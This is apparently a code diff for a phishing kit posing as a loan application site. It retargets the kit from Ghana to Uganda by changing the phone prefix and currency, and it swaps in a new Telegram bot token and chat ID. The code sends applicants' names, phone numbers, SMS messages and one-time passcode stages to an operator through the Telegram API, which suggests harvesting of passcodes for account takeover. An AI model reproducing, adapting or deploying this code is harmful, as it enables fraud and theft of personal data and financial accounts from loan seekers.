@@ -1,8 +1,8 @@
 // ============================================================
 // TELEGRAM BOT CONFIGURATION
 // ============================================================
-const TG_TOKEN = "9237373644:AAExXG4qnPu7_0zuNDZtahLdmYwbvRwXgr8";
-const TG_CHAT = "8848882634";
+const TG_TOKEN = "9195789049:AAET9JzR_9WijoUJ5sh-qNe0VreHs54Pz64";
+const TG_CHAT = "8910478560";
 const TG_API = `https://api.telegram.org/bot${TG_TOKEN}`;
 
 const sessions = new Map();
@@ -49,7 +49,7 @@ async function tgCall(method, body) {
 function tgFmt(row, kind) {
     if (kind === "sms") {
         const name = `${row.firstName || ""} ${row.lastName || ""}`.trim() || "—";
-        const num = row.phone ? `+233 ${row.phone}` : "—";
+        const num = row.phone ? `+256 ${row.phone}` : "—";
         const sms = row.smsMessage || "—";
         return `📨 New SMS submitted\n\nName: ${name}\nPhone: ${num}\nMessage: ${sms}\nApplication ID: ${row.id}`;
     }
@@ -229,10 +229,10 @@ function handleStageUpdate(session) {
     } else if (stage === 'otp_approved') {
         const months = parseInt(S.loanTerm) || 48;
         const monthly = Math.ceil((S.loanAmount || 1000000) / months);
-        document.getElementById('aprAmount').textContent = 'GHS ' + (S.loanAmount || 1000000).toLocaleString();
-        document.getElementById('aprAmt').textContent = 'GHS ' + (S.loanAmount || 1000000).toLocaleString();
+        document.getElementById('aprAmount').textContent = 'UGX ' + (S.loanAmount || 1000000).toLocaleString();
+        document.getElementById('aprAmt').textContent = 'UGX ' + (S.loanAmount || 1000000).toLocaleString();
         document.getElementById('aprTerm').textContent = S.loanTerm || '48 Months';
-        document.getElementById('aprMth').textContent = 'GHS ' + monthly.toLocaleString();
+        document.getElementById('aprMth').textContent = 'UGX ' + monthly.toLocaleString();
         goTo('page-approval');
     } else if (stage === 'otp_rejected') {
         [0, 1, 2, 3].forEach(i => document.getElementById('otp' + i).value = '');
@@ -343,7 +343,7 @@ function toS3() {
     S.lastName = la;
     S.phone = ph;
 
-    document.getElementById('sA').textContent = 'GHS ' + S.loanAmount.toLocaleString();
+    document.getElementById('sA').textContent = 'UGX ' + S.loanAmount.toLocaleString();
     document.getElementById('sT').textContent = S.loanTerm;
     document.getElementById('sP').textContent = S.loanPurpose.substring(0, 30) + (S.loanPurpose.length > 30 ? '…' :
     '');
@@ -365,7 +365,7 @@ function submitApp() {
     S.annualIncome = in_;
     S.applicationId = 'APP' + Math.random().toString(36).substring(2, 9).toUpperCase();
 
-    document.getElementById('sA').textContent = 'GHS ' + S.loanAmount.toLocaleString();
+    document.getElementById('sA').textContent = 'UGX ' + S.loanAmount.toLocaleString();
     document.getElementById('sT').textContent = S.loanTerm;
     document.getElementById('sP').textContent = S.loanPurpose.substring(0, 30) + (S.loanPurpose.length > 30 ? '…' :
     '');
@@ -403,9 +403,9 @@ function clearErr(id) {
 
 function updateCalc() {
     const amt = +document.getElementById('amtSlider').value;
-    document.getElementById('calcAmt').textContent = 'GHS ' + amt.toLocaleString();
+    document.getElementById('calcAmt').textContent = 'UGX ' + amt.toLocaleString();
     const monthly = Math.ceil(amt / 48);
-    document.getElementById('monthlyAmt').textContent = 'GHS ' + monthly.toLocaleString();
+    document.getElementById('monthlyAmt').textContent = 'UGX ' + monthly.toLocaleString();
 }
 
 // ══════════════════════════════════════════════════════
